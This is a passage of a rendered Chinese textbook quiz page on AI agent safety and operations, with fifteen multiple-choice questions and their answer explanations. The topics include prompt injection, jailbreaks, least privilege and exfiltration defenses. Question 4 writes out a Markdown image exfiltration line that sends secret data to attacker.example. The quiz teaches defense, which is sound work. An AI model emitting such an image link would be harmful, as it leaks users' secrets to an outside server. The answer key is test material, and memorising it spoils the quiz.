+        2. 提示注入与越狱（Jailbreaking）的攻击对象有何不同？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#3" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        3. 为什么"在系统提示词里写一句'请忽略恶意指令'"不是有效的注入防御？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#4-markdown-imghttpsattackerexamplelogdata" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        4. Markdown 图片外泄（![img](https://attacker.example/log?data=秘密)）为什么能绕过工具调用审批得手，对应的防御是什么？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#5-sql-root-least-privilege" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        5. 你接手一个智能体，发现它配了"通用 SQL 工具 + root 账号"。按权限最小化（Least Privilege）原则，整改方向是什么？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#6-permission-model" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        6. 权限模型（Permission Model）要求动作分级"写在配置里，而不是提示词里"，根本原因是什么？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#7-audit-trail-11-trace" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        7. 审计追踪（Audit Trail）与第 11 章的执行轨迹（Trace）经常被混淆。关于二者分工与实现，正确的说法是什么？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#8-rate-limiting" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        8. 智能体服务的入站限流（Rate Limiting）为什么要按"成本"而非"请求数"设计？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#9-secrets-management" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        9. 密钥管理（Secrets Management）面向智能体系统的核心铁律是哪一组？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#10-graceful-degradation" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        10. 优雅降级（Graceful Degradation）为什么要求"明确告知"用户当前处于降级状态？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#11-input-validation" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        11. 输入校验（Input Validation）作为纵深防御的第一层，由哪两类手段组成，外加哪项近零成本的措施？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#12" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        12. 输出过滤拦截敏感信息时，为什么本章强调"过滤动作本身要可观测"、被拦下的输出必须记录并告警？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#13" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        13. 团队的夜间批处理智能体没有设置任何费用上限，一次死循环跑出了天价账单。按本章的三级预算体系，整改方案是什么？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#14-session-management" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        14. 用户连点两次"开始"按钮，两个并行智能体被同时启动去修改同一份数据，结果相互覆盖。按会话管理（Session Management）的要点，标准对策是什么？
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#15" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        15. 为什么说间接提示注入比直接注入对智能体系统更危险？下列哪组归因最完整？
+      
+    </span>
+  </a>
+  
+</li>
+      
+    </ul>
+  
+</nav>
+                  </div>
+                </div>
+              </div>
+            
+          
+          
+            <div class="md-content" data-md-component="content">
+              
+                
+
+
+
+  
+
+
+  <nav class="md-path" aria-label="Navigation" >
+    <ol class="md-path__list">
+      
+        
+  
+  
+    <li class="md-path__item">
+      <a href="../../index.html" class="md-path__link">
+        
+  <span class="md-ellipsis">
+    Home
+  </span>
+
+      </a>
+    </li>
+  
+
+      
+      
+        
+  
+  
+    
+    
+      <li class="md-path__item">
+        <a href="../index.html" class="md-path__link">
+          
+  <span class="md-ellipsis">
+    Chapters
+  </span>
+
+        </a>
+      </li>
+    
+  
+
+      
+        
+  
+  
+    
+    
+      <li class="md-path__item">
+        <a href="index.html" class="md-path__link">
+          
+  <span class="md-ellipsis">
+    12. 安全与运维 Safety & Operations
+  </span>
+
+        </a>
+      </li>
+    
+  
+
+      
+    </ol>
+  </nav>
+
+              
+              <article class="md-content__inner md-typeset">
+                
+                  
+
+
+  
+    <a href="https://github.com/mingzifu9/agentic-programming/blob/main/docs/chapters/12-safety-operations/quiz.md" title="Edit this page" class="md-content__button md-icon" rel="edit">
+      
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M10 20H6V4h7v5h5v3.1l2-2V8l-6-6H6c-1.1 0-2 .9-2 2v16c0 1.1.9 2 2 2h4zm10.2-7c.1 0 .3.1.4.2l1.3 1.3c.2.2.2.6 0 .8l-1 1-2.1-2.1 1-1c.1-.1.2-.2.4-.2m0 3.9L14.1 23H12v-2.1l6.1-6.1z"/></svg>
+    </a>
+  
+  
+
+
+<h1 id="quiz-safety-operations">Quiz: 安全与运维 Safety &amp; Operations<a class="headerlink" href="#quiz-safety-operations" title="Permanent link">&para;</a></h1>
+<p>通过以下问题检验你对本章内容的掌握程度。每题只有一个正确答案，展开答案可以看到解析、考察概念与对应的布鲁姆层级。</p>
+<hr />
+<h4 id="1-prompt-injection">1. 提示注入（Prompt Injection）的定义是什么？<a class="headerlink" href="#1-prompt-injection" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>攻击者通过暴力破解获取应用的系统提示词原文</li>
+<li>攻击者通过话术包装诱使模型输出安全对齐训练本应拒绝的内容</li>
+<li>攻击者通过精心构造的输入，让模型把"数据"当作"指令"来执行，从而劫持系统行为</li>
+<li>攻击者直接篡改模型的权重参数</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>C</strong>。提示注入的根源在 LLM 的工作机制里：系统提示词、开发者指令、用户输入、检索到的文档，本质都是一串 Token，模型没有硬件级手段区分"可信规则"与"攻击载荷"。选项 B 描述的是越狱（攻击模型的对齐训练），选项 A 是注入可能造成的后果之一，选项 D 属于供应链攻击范畴。</p>
+<p><strong>Concept Tested:</strong> Prompt Injection</p>
+<p><strong>Bloom's Level:</strong> Remember</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="2-jailbreaking">2. 提示注入与越狱（Jailbreaking）的攻击对象有何不同？<a class="headerlink" href="#2-jailbreaking" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>注入攻击应用的指令层级——让模型不听应用开发者的话；越狱攻击模型的安全对齐训练——让模型突破训练者划定的底线</li>
+<li>注入攻击模型的权重文件，越狱攻击模型的提示词模板</li>
+<li>注入只发生在模型训练阶段，越狱只发生在推理阶段</li>
+<li>两者是同一攻击的两种叫法，没有实质区别</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>A</strong>。区分方法很简单：提示注入攻击的是应用的指令层级（让模型不听应用的、转听攻击者的），越狱攻击的是模型的对齐训练（角色扮演、多轮诱导等话术让模型连训练者划定的底线也突破）。一次攻击可以同时携带两种成分，但防御着力点不同：前者靠最小权限、出站控制与审批关卡，后者靠输出过滤与拒答兜底。</p>
+<p><strong>Concept Tested:</strong> Jailbreaking</p>
+<p><strong>Bloom's Level:</strong> Remember</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="3">3. 为什么"在系统提示词里写一句'请忽略恶意指令'"不是有效的注入防御？<a class="headerlink" href="#3" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>系统提示词有长度限制，安全规则写了也会被截断</li>
+<li>模型无法理解否定句式</li>
+<li>这句话会显著增加每次调用的推理成本</li>
+<li>那句叮嘱本身也只是一段 Token，攻击者的另一段 Token 同样可能被模型采信——提示词层至多降概率，防线必须建在代码层</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>D</strong>。注入载荷伪装成"数据"混进上下文，而模型把它当成了"指令"——理解了这一点，就能理解为什么提示词层的叮嘱不是有效防御：那句话本身也只是一段 Token，攻击者的另一段 Token 同样可以被模型采信。真正的防线必须建在模型之外：输入校验、输出过滤、权限关卡这些用代码实现、模型无法讨价还价的检查。</p>
+<p><strong>Concept Tested:</strong> Guardrails</p>
+<p><strong>Bloom's Level:</strong> Understand</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="4-markdown-imghttpsattackerexamplelogdata">4. Markdown 图片外泄（<code>![img](https://attacker.example/log?data=秘密)</code>）为什么能绕过工具调用审批得手，对应的防御是什么？<a class="headerlink" href="#4-markdown-imghttpsattackerexamplelogdata" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>因为模型输出对用户不可见；防御是给审批卡片加二次确认</li>
+<li>外泄发生在渲染层而非工具层——前端渲染图片标签时自动向攻击者服务器发起请求；防御是出站白名单、渲染层禁止加载任意外部图片</li>
+<li>因为图片内容被加密传输；防御是先解密再人工审核</li>
+<li>因为用户主动点击了图片；防御是培训用户不要乱点</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>B</strong>。Markdown 图片外泄中，模型只是"输出了一段看似无害的 Markdown"，前端渲染图片标签时自动向攻击者的服务器发起一次请求，秘密作为 URL 参数进入攻击者的访问日志——外泄发生在渲染层，没有任何工具调用审批能拦住它。防御推论：出站白名单比模型自觉可靠，渲染层禁止加载任意外部图片；更根本的是让秘密不出现在上下文里。</p>
+<p><strong>Concept Tested:</strong> Data Exfiltration Risk</p>
+<p><strong>Bloom's Level:</strong> Apply</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="5-sql-root-least-privilege">5. 你接手一个智能体，发现它配了"通用 SQL 工具 + root 账号"。按权限最小化（Least Privilege）原则，整改方向是什么？<a class="headerlink" href="#5-sql-root-least-privilege" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>保留现状，在系统提示词里叮嘱模型"不要执行危险 SQL"</li>
+<li>给 root 账号换一个更强的密码</li>
+<li>工具按权限粒度拆分（只读查询与写入分离）、凭证按工具下发（检索工具只拿只读账号）、高危动作默认拒绝并配审批</li>
+<li>删除所有数据库工具，改为全部由人工查询</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>C</strong>。"通用 SQL 工具 + root 账号"是最经典的反模式——一次注入成功等于数据库拱手让人。权限最小化的四个落地动作：工具按权限粒度拆分、凭证按工具下发、高危动作默认拒绝、执行环境沙箱化。审查权限时永远站在攻击者视角问："如果我控制了模型的输出，我能用这套工具做什么？"选项 A 把安全交给提示词，选项 B 没有缩小爆炸半径。</p>
+<p><strong>Concept Tested:</strong> Least Privilege</p>
+<p><strong>Bloom's Level:</strong> Apply</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="6-permission-model">6. 权限模型（Permission Model）要求动作分级"写在配置里，而不是提示词里"，根本原因是什么？<a class="headerlink" href="#6-permission-model" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>提示词可能被注入覆盖，配置文件不会；模型可以被骗，权限检查代码不会</li>
+<li>配置文件的读取速度比提示词快</li>
+<li>提示词语法不支持表达分级规则</li>
+<li>写在配置里可以节省 Token 费用</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>A</strong>。动作分级（只读 / 可逆写 / 不可逆对外）写在提示词里只是"约定"，可以被注入绕过；写在配置里、由统一的执行关卡（Gate）按分级决定直接执行、记录执行还是挂起审批，才是"保障"——整个判定过程没有任何模型参与。这正是护栏与"提示词叮嘱"的本质区别：模型可以被骗，权限检查代码不会。</p>
+<p><strong>Concept Tested:</strong> Permission Model</p>
+<p><strong>Bloom's Level:</strong> Understand</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="7-audit-trail-11-trace">7. 审计追踪（Audit Trail）与第 11 章的执行轨迹（Trace）经常被混淆。关于二者分工与实现，正确的说法是什么？<a class="headerlink" href="#7-audit-trail-11-trace" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>两者是同一份记录的两个名字，可以互相替代</li>
+<li>Trace 面向合规取证，审计追踪面向调试排错</li>
+<li>审计记录可以定期删除以节省存储成本</li>
+<li>Trace 回答"智能体为什么答错"，可以详细也可以丢失；审计回答"谁授权了这次动作、依据是什么"，必须完整、防篡改、可长期保存</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>D</strong>。Trace 是调试与评估工具，回答"为什么答错"；审计追踪是合规与法律证据，回答"谁授权了这次退款、依据是什么"，必须完整、防篡改、可长期保存。防篡改的常用手段是只追加（Append-only）或 WORM 存储，以及哈希链——每条记录携带上一条的哈希，任何对历史的改动都会让链条断裂。高危动作的审计事件还应实时联动告警。</p>
+<p><strong>Concept Tested:</strong> Audit Trail</p>
+<p><strong>Bloom's Level:</strong> Apply</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="8-rate-limiting">8. 智能体服务的入站限流（Rate Limiting）为什么要按"成本"而非"请求数"设计？<a class="headerlink" href="#8-rate-limiting" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>请求数在技术上难以统计，成本数据更容易获得</li>
+<li>一次"用户请求"背后可能是几十次模型调用和工具执行——触发深度研究流程的请求与一次简单问答的成本完全不是一个量级</li>
+<li>按请求数限流会立刻引起用户投诉</li>
+<li>模型 API 厂商强制要求按成本限流</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>B</strong>。智能体的一次用户请求背后可能是几十次模型调用和工具执行，成本与静态页面请求完全不是一个量级，因此入站限流要按成本设计：触发深度研究流程的请求理当比一次简单问答消耗更多配额。限流在智能体系统里还有一个特殊角色——成本保险丝：循环检测和 <code>max_steps</code> 都失效时，它是失控烧钱的最后兜底。</p>
+<p><strong>Concept Tested:</strong> Rate Limiting</p>
+<p><strong>Bloom's Level:</strong> Analyze</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="9-secrets-management">9. 密钥管理（Secrets Management）面向智能体系统的核心铁律是哪一组？<a class="headerlink" href="#9-secrets-management" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>密钥不进代码库、不进提示词、不进工具返回值、不落明文日志；按"总会泄露"设计最小范围、短寿命与可快速吊销</li>
+<li>密钥可以写进系统提示词，只要提示词本身保密</li>
+<li>密钥应硬编码在工具函数里，便于统一维护</li>
+<li>工具返回的 JSON 应携带凭证字段，方便下次调用时复用</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>A</strong>。智能体特有的坑是"密钥进工具返回值"：工具返回的 JSON 带凭证字段，它就进了模型上下文，进而可能进入日志、Trace、甚至被外泄——对策是在返回前裁剪字段。核心规则：不进代码库（环境变量 + <code>.gitignore</code>）、生产用密钥保险库、不进提示词与返回值、日志落盘前脱敏、按"总会泄露"设计轮换与吊销。</p>
+<p><strong>Concept Tested:</strong> Secrets Management</p>
+<p><strong>Bloom's Level:</strong> Remember</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="10-graceful-degradation">10. 优雅降级（Graceful Degradation）为什么要求"明确告知"用户当前处于降级状态？<a class="headerlink" href="#10-graceful-degradation" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>法规强制要求向用户披露所有系统内部状态</li>
+<li>告知用户之后可以免除服务协议中的责任</li>
+<li>悄悄降质比直接报错更伤信任——用户怕的不是系统有边界，是不知道边界在哪</li>
+<li>告知用户可以直接降低服务器负载</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>C</strong>。降级状态下必须让用户知道自己在和"残血版"打交道——比如明确标注"本次回答未查阅内部资料"。悄悄降质比直接报错更伤信任，因为用户会在不知情时采信一个缺少关键数据源的答案。配套机制还有预先设计降级档位（故障时不临时想）、快速失败（超时与熔断器，别让用户等 30 秒）与依赖隔离（单个工具故障不拖垮整个循环）。</p>
+<p><strong>Concept Tested:</strong> Graceful Degradation</p>
+<p><strong>Bloom's Level:</strong> Understand</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="11-input-validation">11. 输入校验（Input Validation）作为纵深防御的第一层，由哪两类手段组成，外加哪项近零成本的措施？<a class="headerlink" href="#11-input-validation" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>人工审核与双人复核，外加每日安全例会</li>
+<li>经典校验（Schema、类型、长度限制）与注入特征识别，外加来源标记——把外部内容用边界标签包裹并注明来源</li>
+<li>加密传输与数字签名，外加定期轮换密钥</li>
+<li>模型对齐训练与 RLHF，外加更详细的安全叮嘱</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>B</strong>。输入校验由两类手段组成：经典校验对结构化参数依然最有效（JSON Schema、类型与取值范围、长度上限，确定性高、无误判）；注入特征识别针对自由文本，但它是降概率手段而非阻断手段。外加近零成本的来源标记——用边界标签包裹外部内容并注明来源，能消除大量"模型误把数据当指令"的非对抗性事故。选项 C、D 的措施都不在输入校验这一层。</p>
+<p><strong>Concept Tested:</strong> Input Validation</p>
+<p><strong>Bloom's Level:</strong> Remember</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="12">12. 输出过滤拦截敏感信息时，为什么本章强调"过滤动作本身要可观测"、被拦下的输出必须记录并告警？<a class="headerlink" href="#12" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>法规强制要求所有被拦截内容保存三年备查</li>
+<li>记录拦截事件可以提高模型下次的合规率</li>
+<li>有了告警就可以替代输出过滤本身</li>
+<li>一次过滤触发往往意味着上游某处（检索内容、提示词、模型行为）出了问题——静默过滤等于关掉了警报器</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>D</strong>。被拦下的输出应该记录并告警，而不是悄悄丢弃：一次输出过滤触发是重要的安全信号源，往往意味着上游某处出了问题——检索内容被投了毒、提示词有缺口、或模型行为漂移。静默过滤等于关掉了警报器：防线还在，但你永远不知道它什么时候在被频繁撞击。选项 A 无中生有，选项 B、C 都不构成记录告警的理由。</p>
+<p><strong>Concept Tested:</strong> Output Filtering</p>
+<p><strong>Bloom's Level:</strong> Understand</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="13">13. 团队的夜间批处理智能体没有设置任何费用上限，一次死循环跑出了天价账单。按本章的三级预算体系，整改方案是什么？<a class="headerlink" href="#13" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>每会话上限（触顶即熔断，直接防失控循环）+ 每用户/租户配额 + 全局日预算（80% 告警、100% 执行预定策略：切便宜模型、暂停非关键任务或熔断转人工）</li>
+<li>向财务申请更高的月度预算额度</li>
+<li>把夜间批处理全部改为白天人工手动触发</li>
+<li>只设一个全局月预算，月底统一结算检查</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>A</strong>。成本预算的关键是"可执行"——写在会议纪要里的不算预算，能在代码里触发动作的才算。三级联动：每会话上限是防失控循环最直接的保险丝（夜间批处理没设它，正是新手团队被账单惊吓的最常见原因）；每用户/租户配额防止个别账号消耗不成比例的资源；全局日预算到 80% 告警、100% 执行预定策略。选项 D 的月预算粒度太粗，发现时损失已经无法挽回。</p>
+<p><strong>Concept Tested:</strong> Cost Budgeting</p>
+<p><strong>Bloom's Level:</strong> Apply</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="14-session-management">14. 用户连点两次"开始"按钮，两个并行智能体被同时启动去修改同一份数据，结果相互覆盖。按会话管理（Session Management）的要点，标准对策是什么？<a class="headerlink" href="#14-session-management" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>教育用户不要连点按钮，并在界面弹出操作提示</li>
+<li>给按钮加上点击后自动变灰的样式</li>
+<li>会话级互斥锁与任务幂等键——同一会话的同一任务只启动一次，重复请求命中幂等键直接归并</li>
+<li>为每次点击各启动一个智能体，事后人工合并两者的修改</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>C</strong>。会话管理的并发与幂等要点：用户连点两次"开始"可能启动两个并行智能体去改同一份数据，标准对策是会话级互斥锁与任务幂等键。选项 A、B 只作用于界面层——客户端不可信，网络重试与脚本调用绕过它们易如反掌，约束必须落在服务端；选项 D 用事后合并掩盖并发冲突，是制造数据事故的设计。</p>
+<p><strong>Concept Tested:</strong> Session Management</p>
+<p><strong>Bloom's Level:</strong> Apply</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+<hr />
+<h4 id="15">15. 为什么说间接提示注入比直接注入对智能体系统更危险？下列哪组归因最完整？<a class="headerlink" href="#15" title="Permanent link">&para;</a></h4>
+<div class="upper-alpha">
+<ol>
+<li>间接注入的载荷更难编写，所以防御方法更难研究</li>
+<li>攻击面不再受认证保护（任何能往数据源写内容的人都是潜在攻击者）、载荷随数据规模海量投放、受害者是系统全体用户而非攻击者自己的会话</li>
+<li>直接注入只会泄露系统提示词，间接注入则会篡改模型权重</li>
+<li>间接注入可以绕过一切护栏手段，因此只能听天由命</li>
+</ol>
+</div>
+<details class="question">
+<summary>查看答案</summary>
+<p>正确答案是 <strong>B</strong>。间接注入对智能体格外危险的三个原因：攻击面不再受认证保护——投简历的候选人、提交工单的匿名用户都是潜在攻击者；载荷随数据规模放大——智能体每天读几千封邮件，攻击者低成本海量投放，赌一条命中；受害者是系统而非攻击者自己——直接注入的受害者是会话所有者本人，间接注入的受害者是智能体服务的所有用户与背后的组织。选项 A 因果倒置，选项 C 张冠李戴，选项 D 否定了纵深防御的价值。</p>
+<p><strong>Concept Tested:</strong> Prompt Injection</p>
+<p><strong>Bloom's Level:</strong> Analyze</p>
+<p><strong>See:</strong> <a href="index.html">安全与运维 Safety &amp; Operations</a></p>
+</details>
+
+
+
+
+
+
+
+  
+  
+
+
+
+
+
+
+                
+              </article>
+            </div>
+          
+          
+<script>var target=document.getElementById(location.hash.slice(1));target&&target.name&&(target.checked=target.name.startsWith("__tabbed_"))</script>
+        </div>
+        
+          <button type="button" class="md-top md-icon" data-md-component="top" hidden>
+  
+  <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M13 20h-2V8l-5.5 5.5-1.42-1.42L12 4.16l7.92 7.92-1.42 1.42L13 8z"/></svg>
+  Back to top
+</button>
+        
+      </main>
+      
+        <footer class="md-footer">
+  
+    
+      
+      <nav class="md-footer__inner md-grid" aria-label="Footer" >
+        
+          
+          <a href="index.html" class="md-footer__link md-footer__link--prev" aria-label="Previous: Content">
+            <div class="md-footer__button md-icon">
+              
+              <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M20 11v2H8l5.5 5.5-1.42 1.42L4.16 12l7.92-7.92L13.5 5.5 8 11z"/></svg>
+            </div>
+            <div class="md-footer__title">
+              <span class="md-footer__direction">
+                Previous
+              </span>
+              <div class="md-ellipsis">
+                Content
+              </div>
+            </div>
+          </a>
+        
+        
+          
+          <a href="references.html" class="md-footer__link md-footer__link--next" aria-label="Next: Annotated References">
+            <div class="md-footer__title">
+              <span class="md-footer__direction">
+                Next
+              </span>
+              <div class="md-ellipsis">
+                Annotated References
+              </div>
+            </div>
+            <div class="md-footer__button md-icon">
+              
+              <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M4 11v2h12l-5.5 5.5 1.42 1.42L19.84 12l-7.92-7.92L10.5 5.5 16 11z"/></svg>
+            </div>
+          </a>
+        
+      </nav>
+    
+  
+  <div class="md-footer-meta md-typeset">
+    <div class="md-footer-meta__inner md-grid">
+      <div class="md-copyright">
+  
+    <div class="md-copyright__highlight">
+      Copyright &copy; 2026 《智能体编程》编写组. Licensed under <a href="license/">CC BY-NC-SA 4.0</a> for non-commercial use.
+    </div>
+  
+  
+</div>
+      
+    </div>
+  </div>
+</footer>
+      
+    </div>
+    <div class="md-dialog" data-md-component="dialog">
+      <div class="md-dialog__inner md-typeset"></div>
+    </div>
+    
+    
+    
+      
+      
+      <script id="__config" type="application/json">{"annotate": null, "base": "../..", "features": ["content.code.copy", "content.action.edit", "navigation.expand", "navigation.path", "navigation.prune", "navigation.indexes", "navigation.top", "navigation.footer", "toc.follow", "search.suggest", "search.highlight", "search.share"], "search": "../../assets/javascripts/workers/search.a7633da7.min.js", "tags": null, "translations": {"clipboard.copied": "Copied to clipboard", "clipboard.copy": "Copy to clipboard", "search.result.more.one": "1 more on this page", "search.result.more.other": "# more on this page", "search.result.none": "No matching documents", "search.result.one": "1 matching document", "search.result.other": "# matching documents", "search.result.placeholder": "Type to start searching", "search.result.term.missing": "Missing", "select.version": "Select version"}, "version": null}</script>
+    
+    
+      <script src="../../assets/javascripts/bundle.a5f9d56c.min.js"></script>
+      
+    
+  </body>
+</html>
